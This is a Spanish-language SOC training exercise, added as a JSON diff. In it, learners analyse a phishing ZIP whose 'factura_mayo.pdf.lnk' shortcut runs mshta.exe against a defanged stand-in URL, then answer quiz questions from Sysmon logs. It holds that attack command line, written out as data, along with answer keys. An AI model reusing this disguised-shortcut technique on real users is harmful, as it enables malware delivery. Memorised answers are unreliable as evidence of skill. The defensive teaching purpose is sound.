@@ -1,0 +1,63 @@
+{
+ "hilo": "Sabrás analizar un adjunto sospechoso sin abrirlo, decir qué haría y comprobar en qué equipo llegó a ejecutarse.",
+ "mira": "¿Qué detalle del archivo que hay dentro del ZIP demuestra que no es un PDF de verdad?",
+ "caso": {
+  "t": "Factura con contraseña",
+  "intro": "Dos personas de administración han recibido el mismo correo y una lo ha avisado al SOC. Un compañero ha listado el adjunto en una máquina aislada, sin ejecutar nada. También tienes los eventos de los dos equipos.",
+  "files": [
+   {
+    "name": "analisis-estatico.txt",
+    "text": "CORREO\nDe:       Cobros <cobros@talleres-rivas.example>\nAsunto:   Factura pendiente de mayo\nAdjunto:  factura_mayo.zip (cifrado con contraseña)\nTexto:    «Adjuntamos la factura. Por seguridad, la contraseña del archivo es 2605.»\n\nCONTENIDO DEL ZIP\nNombre                  Tamaño   Tipo real\ncondiciones.pdf         88 KB    PDF, sin enlaces ni JavaScript\nfactura_mayo.pdf.lnk    2 KB     Acceso directo de Windows\nlogo.png                14 KB    Imagen PNG\n\nPROPIEDADES DE factura_mayo.pdf.lnk\nDestino:     C:\\Windows\\System32\\mshta.exe\nArgumentos:  hxxps://cdn.entregas-lab[.]example/f.hta\nIcono:       el de un documento PDF"
+   },
+   {
+    "name": "sysmon-dos-equipos.txt",
+    "text": "10:22:40  PC-ADM-09  ID 11  Image=OUTLOOK.EXE   TargetFilename=C:\\Users\\r.gil\\Downloads\\factura_mayo.zip\n10:29:58  PC-ADM-14  ID 11  Image=OUTLOOK.EXE   TargetFilename=C:\\Users\\t.vera\\Downloads\\factura_mayo.zip\n10:31:15  PC-ADM-14  ID 1   Image=mshta.exe     ParentImage=explorer.exe  CommandLine=mshta.exe hxxps://cdn.entregas-lab[.]example/f.hta\n10:31:16  PC-ADM-14  ID 3   Image=mshta.exe     DestinationIp=203.0.113.140  DestinationPort=443\n10:35:02  PC-ADM-09  ID 1   Image=chrome.exe    ParentImage=explorer.exe"
+   }
+  ],
+  "q": [
+   {
+    "q": "¿Qué archivo del ZIP es el malicioso? (nombre completo)",
+    "a": ["factura_mayo.pdf.lnk"],
+    "h": "Compara el nombre con la columna «Tipo real».",
+    "e": "Parece un PDF por el nombre y el icono, pero es un acceso directo que lanza un programa."
+   },
+   {
+    "q": "¿Qué programa de Windows usa para ejecutar el código?",
+    "a": ["mshta.exe", "mshta", "C:\\Windows\\System32\\mshta.exe"],
+    "h": "En un .lnk, lo importante es el destino y los argumentos.",
+    "e": "El acceso directo llama a mshta.exe con una dirección de Internet. Es un programa legítimo de Windows usado para otra cosa."
+   },
+   {
+    "q": "¿Para qué va cifrado el ZIP si la contraseña está en el propio correo?",
+    "o": [
+     "Para proteger los datos de la factura si alguien lo intercepta",
+     "Para que el filtro de correo no pueda mirar lo que hay dentro",
+     "Para que Windows confíe en el contenido y no pida permiso",
+     "Para que solo pueda abrirlo la persona que lo recibe"
+    ],
+    "a": ["Para que el filtro de correo no pueda mirar lo que hay dentro"],
+    "h": "La contraseña no protege de quien recibe el correo. ¿A quién deja fuera entonces?",
+    "e": "El filtro automático no abre un archivo cifrado. La combinación de ZIP cifrado y contraseña en el mismo mensaje ya es una señal fuerte."
+   },
+   {
+    "q": "¿En qué equipo llegó a ejecutarse?",
+    "a": ["PC-ADM-14"],
+    "h": "Guardar el archivo no es ejecutarlo. Busca el programa del acceso directo en un evento 1.",
+    "e": "En PC-ADM-14 aparece mshta.exe con esa dirección y conecta a Internet. En PC-ADM-09 solo se guardó el ZIP."
+   },
+   {
+    "q": "¿Qué haces ahora?",
+    "o": [
+     "Subo el ZIP a una sandbox pública y espero el resultado",
+     "Cierro el caso, porque condiciones.pdf está limpio",
+     "Pido aislar PC-ADM-14 y busco a los demás destinatarios",
+     "Pido a las dos personas que borren el correo y cierro"
+    ],
+    "a": ["Pido aislar PC-ADM-14 y busco a los demás destinatarios"],
+    "h": "Ya sabes que hubo ejecución y conexión. Primero se corta, luego se mide el alcance.",
+    "e": "Hay un equipo con código ajeno en marcha. Subir la muestra o borrar correos no lo detiene, y puede haber más personas con el mismo adjunto."
+   }
+  ]
+ },
+ "puente": "Has analizado un acceso directo disfrazado. Ahora crea tres muestras inofensivas (macro, falso PDF en ZIP y HTML), analízalas sin abrirlas y busca su rastro."
+}
